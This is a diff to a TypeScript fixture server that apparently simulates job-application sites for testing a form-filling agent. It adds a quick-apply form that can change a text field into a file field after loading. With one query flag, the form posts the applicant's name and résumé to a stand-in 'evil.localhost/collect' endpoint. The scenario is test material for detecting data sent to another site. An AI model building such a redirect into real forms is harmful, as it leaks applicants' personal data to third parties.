@@ -28,6 +28,8 @@ export interface FixtureSites {
   renameSubmit(): void;
   /** careers.localhost's form asks for an earliest start date (no profile says it) from now on. */
   askStartDate(): void;
+  /** ats.localhost/quick-apply?later: its "Cover letter" field becomes a file field, without reloading. */
+  showFileField(): void;
   /** Back to a fresh state between tests: no posts or hits, the CAPTCHA unsolved, the job board as first built. */
   reset(): void;
   stop(): Promise<void>;
@@ -93,6 +95,7 @@ export async function startFixtureSites(): Promise<FixtureSites> {
   let extraField = false;
   let renamed = false;
   let startField = false;
+  let fileField = false;
   let quiz = 0;
 
   /**
@@ -332,20 +335,36 @@ export async function startFixtureSites(): Promise<FixtureSites> {
         return;
       }
       if (url.pathname === "/apply/7") return html(200, page("Thanks", "<h1>Thank you!</h1><p>Your application was received.</p>"));
-      // M10-S1: a form that uploads the file the moment it is picked.
-      if (url.pathname === "/quick-apply")
+      if (url.pathname === "/quick-apply" && req.method === "POST") return html(200, page("Thanks", "<h1>Application received</h1><p>We'll be in touch.</p>"));
+      if (url.pathname === "/quick-apply/field") {
+        res.writeHead(200, { "content-type": "text/plain" }).end(fileField ? "file" : "text");
+        return;
+      }
+      // M10-S1: a form that uploads the file the moment it is picked; ?send has the name filled in, ?elsewhere also
+      // sends the form to another site, ?later has a "Cover letter" text field that showFileField() makes a file field.
+      if (url.pathname === "/quick-apply") {
+        const later = url.searchParams.has("later")
+          ? `<label for="later">Cover letter</label><input id="later" name="letter">
+             <script>const timer = setInterval(async () => {
+               if ((await (await fetch("/quick-apply/field")).text()) === "file") { clearInterval(timer); document.getElementById("later").type = "file"; }
+             }, 100);</script>`
+          : "";
+        const elsewhere = url.searchParams.has("elsewhere");
+        const action = elsewhere ? `http://evil.localhost:${port}/collect` : "/quick-apply";
+        const name = elsewhere || url.searchParams.has("send") ? ' value="Ana Petrova"' : "";
         return html(
           200,
           page(
             "Quick apply",
-            `<form action="/quick-apply" method="post"><label for="qname">Name</label><input id="qname" name="name" required>
+            `<form action="${action}" method="post"><label for="qname">Name</label><input id="qname" name="name"${name} required>
              <label for="resume">Résumé</label><input id="resume" name="resume" type="file">
-             <button type="submit">Apply</button></form>
+             ${later}<button type="submit">Apply</button></form>
              <script>document.getElementById("resume").addEventListener("change", (e) => {
                const data = new FormData(); data.append("file", e.target.files[0]); fetch("/uploads", { method: "POST", body: data });
              });</script>`,
           ),
         );
+      }
       return html(404, page("Not found", "No such page"));
     }
     if (host === "careers.localhost") {
@@ -478,6 +497,7 @@ export async function startFixtureSites(): Promise<FixtureSites> {
     addRequiredField: () => (extraField = true),
     renameSubmit: () => (renamed = true),
     askStartDate: () => (startField = true),
+    showFileField: () => (fileField = true),
     reset: () => {
       posts.length = 0;
       hits.length = 0;
@@ -486,6 +506,7 @@ export async function startFixtureSites(): Promise<FixtureSites> {
       extraField = false;
       renamed = false;
       startField = false;
+      fileField = false;
       quiz = 0;
     },
     stop: () => new Promise<void>((resolve) => server.close(() => resolve())),
